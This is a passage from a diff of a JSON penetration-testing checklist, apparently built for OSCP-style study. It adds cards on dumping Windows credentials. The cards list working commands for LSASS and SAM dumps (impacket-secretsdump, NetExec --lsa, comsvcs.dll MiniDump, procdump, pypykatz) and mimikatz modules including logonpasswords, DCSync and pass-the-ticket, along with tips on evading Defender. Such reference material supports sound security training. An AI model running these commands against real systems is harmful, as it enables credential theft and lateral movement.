+   }
+  ],
+  "priority": 5,
+  "seeAlso": null
+ },
+ {
+  "id": "v3-adx-6",
+  "phase": "Reference: Credential Dumping",
+  "title": "LSASS credential dump methods",
+  "description": "Multiple ways to dump credentials from LSASS process memory. Try these on every compromised Windows host — cached domain creds, NTLM hashes, and Kerberos tickets.",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
+    "explanation": "Remote LSA secrets dump over SMB: service account passwords, autologon credentials and cached domain logons, without dropping anything on the host",
+    "env": "kali"
+   },
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
+    "explanation": "The fuller remote dump — local SAM, LSA secrets and cached domain credentials in one go. The usual first move once you have admin on a host",
+    "env": "kali"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "kind": "check",
+  "objective": "Harvest the credentials cached on a Windows host you already own — NT hashes, service account passwords and Kerberos tickets — to find the account that moves you onward.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Local administrator or SYSTEM on the target host",
+    "need": "root"
+   },
+   {
+    "text": "A credential or hash that grants that access, for the remote methods",
+    "need": "cred"
+   },
+   {
+    "text": "Host-specific: these target $IP, the machine you own, not the domain",
+    "need": "target"
+   }
+  ],
+  "expected": "The --lsa run prints the host's LSA secrets: DPAPI keys, any _SC_<service> entries with a service account's cleartext password, and cached domain logon hashes (DCC2). secretsdump prints the SAM rows as user:RID:lm:nt:::, then the LSA block, then cached credentials. pypykatz prints per logon session: username, domain, NT hash, and sometimes a plaintext from wdigest or credman.",
+  "interpretation": "Read the three kinds of credential apart, because they are not interchangeable. Local SAM hashes are usable with pass-the-hash but only against that host and others sharing the password, and only with --local-auth. LSA secrets are the best prize here: a service account's password appears in cleartext, and service accounts are often domain accounts with rights elsewhere. Cached domain credentials (the DCC2 or 'mscash' entries) cannot be used for pass-the-hash at all — they are a separate, slow-to-crack format, so do not waste time trying to relay them. LSASS itself gives you NT hashes for every session on the box and, occasionally, plaintext. The remote methods are the ones to prefer: they need no upload, no AV evasion and no cleanup. Reach for a dump-and-parse only when the remote dump is refused or when you want tickets as well as hashes. If you do dump, dump and parse offline rather than running a credential tool on the target — it is quieter and it means a failed parse costs you nothing. Expect specific failures. ACCESS_DENIED on the remote dump means your account is not actually local admin on this host, which is a finding about the account. An empty LSASS parse usually means a protected process or a truncated dump, not an empty machine. And a freshly rebooted host has almost nothing in memory, so a thin result may just mean nobody has logged in since. Finally, the point of this card is the next hop: the credential you want is the one belonging to a user or service that has rights on a host you do not yet own, so check every account you find against the domain before moving on.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Credentials recovered — validate each against the domain and the other hosts, and record which account came from where. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "The dumps ran and produced only the local accounts you already had, with no domain credentials cached — complete, this host is a dead end for credentials. COMPLETE."
+   },
+   {
+    "set": "review",
+    "when": "A dump was taken but parsing gives little or nothing — the dump may be truncated or the process protected; retry the remote method instead."
+   },
+   {
+    "set": "blocked",
+    "when": "ACCESS_DENIED everywhere — you do not have administrative access on this host yet, so do local privilege escalation first. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass.dmp full",
+    "explanation": "[WIN] Dump LSASS with a signed DLL that ships with Windows, so nothing has to be uploaded. Then exfiltrate the .dmp and parse it offline",
+    "note": "The comma placement after comsvcs.dll is part of the syntax. Needs SYSTEM in practice, Defender watches LSASS handle opens closely, and the dump file is large — delete it afterwards."
+   },
+   {
+    "cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+    "explanation": "[WIN] Procdump from Sysinternals: signed, often tolerated by AV, writes the same kind of dump for offline parsing",
+    "note": "Must be transferred to the target first; it is not in Kali's windows-resources. -accepteula avoids the licence prompt hanging."
+   },
+   {
+    "cmd": "pypykatz lsa minidump lsass.dmp",
+    "explanation": "Parse a dump you brought back, on Kali, with no Windows tooling involved. This is the safe half of the dump-then-parse pattern",
+    "note": "pypykatz is installed. Dumps from newer Windows builds sometimes parse incompletely — check you got hashes and not just structure."
+   }
+  ],
+  "conditional": {
+   "when": "you have local administrator or SYSTEM on a Windows host. Everything here needs that first, and nothing here escalates you on the host itself"
+  },
+  "seeAlso": [
+   {
+    "id": "v3-wpe-2",
+    "title": "SeDebugPrivilege exploitation",
+    "why": "how SeDebugPrivilege is obtained in the first place"
+   }
+  ],
+  "priority": 5
+ },
+ {
+  "id": "v3-adx-7",
+  "phase": "Reference: Credential Dumping",
+  "title": "Mimikatz reference commands",
+  "description": "Mimikatz is the Swiss Army knife for Windows credential attacks. Run from a compromised Windows host with admin privileges. Key modules for OSCP exam scenarios.",
+  "commands": [
+   {
+    "cmd": "privilege::debug",
+    "explanation": "Enable SeDebugPrivilege in the current token. Required before the sekurlsa modules, and the first thing to run in any mimikatz session"
+   },
+   {
+    "cmd": "sekurlsa::logonpasswords",
+    "explanation": "[WIN · mimikatz] The workhorse: NT hashes for every logon session, plus Credential Manager plaintexts and wdigest passwords where wdigest is enabled. Needs local admin with debug privilege, not SYSTEM"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Look up the right mimikatz module for the credential you want and the privilege level each one actually requires.",
+  "env": "windows",
+  "expected": "privilege::debug answers \"Privilege '20' OK\". sekurlsa::logonpasswords prints a block per authentication package per session, with Username, Domain, NTLM and SHA1 fields, and a Password field that reads (null) unless wdigest or Credential Manager holds a plaintext. lsadump::sam prints RID and NTLM per local user. sekurlsa::tickets /export writes one .kirbi file per ticket and lists them.",
+  "interpretation": "The privilege requirements are the part people get wrong, and they differ per module: the sekurlsa family needs local administrator with SeDebugPrivilege enabled, lsadump::sam needs SYSTEM because the hive is locked, and lsadump::dcsync needs neither — it needs replication rights in the directory and will work as a plain domain user who has been granted them. If privilege::debug fails, you are not elevated, and nothing after it will work. Two realities to plan around. Defender detects mimikatz by signature on sight, so on a current Windows host you will often not get it running at all, and the impacket and NetExec equivalents from Kali are both quieter and less work. A Password field reading (null) is the normal, correct result on anything since Server 2012 R2, where wdigest no longer caches plaintexts — so take the NTLM hash and use it with pass-the-hash rather than hunting for a cleartext that is not there. Mimikatz also reads only what is in memory now: a freshly rebooted host holds one session, and the interesting credential may simply not be loaded. Finally, mind the build. Mimikatz is version-sensitive against Windows internals, and an old binary on a new host produces empty or malformed output that looks like an empty machine; if the structure parses but the hashes do not, suspect the binary before the host.",
+  "alternatives": [
+   {
+    "cmd": "lsadump::dcsync /user:domain\\Administrator",
+    "explanation": "[WIN · mimikatz] DCSync from a Windows host: replicate one account's secrets straight out of the DC over DRSUAPI. Runs from any domain-joined machine, but needs replication rights on the domain object",
+    "note": "Needs Domain Admin or the DS-Replication-Get-Changes rights, not SYSTEM. The equivalent from Kali is impacket-secretsdump, which is usually easier."
+   },
+   {
+    "cmd": "lsadump::sam",
+    "explanation": "[WIN · mimikatz] Local SAM hashes from the registry hives. This one genuinely needs SYSTEM, because the SAM hive is locked by the OS",
+    "note": "Get SYSTEM first — token::elevate inside mimikatz, or come in via impacket-psexec."
+   },
+   {
+    "cmd": "kerberos::ptt ticket.kirbi",
+    "explanation": "[WIN · mimikatz] Pass-the-ticket: load a .kirbi ticket into the current logon session so native Windows tools use it",
+    "note": "The ticket must not be expired, and it only applies to the session you injected it into."
+   },
+   {
+    "cmd": "sekurlsa::tickets /export",
+    "explanation": "[WIN · mimikatz] Export every Kerberos ticket in memory to .kirbi files in the working directory. Local admin with debug privilege is enough",
+    "note": "Writes files to disk in the current directory. Look for a ticket belonging to a more privileged account than yours."
+   },
+   {
+    "cmd": "powershell -ep bypass -f markkatz.ps1 -Auto -Module all",
+    "explanation": "Your own wizard on top of mimikatz.exe: LSASS, SAM and DPAPI into per-user tables instead of the wall of text"
+   }
+  ],
+  "priority": 6,
+  "seeAlso": [
+   {
+    "id": "v4-tool-markkit",
+    "label": "markkatz"
+   }
+  ]
  },
  {
   "id": "v3-ref-5",
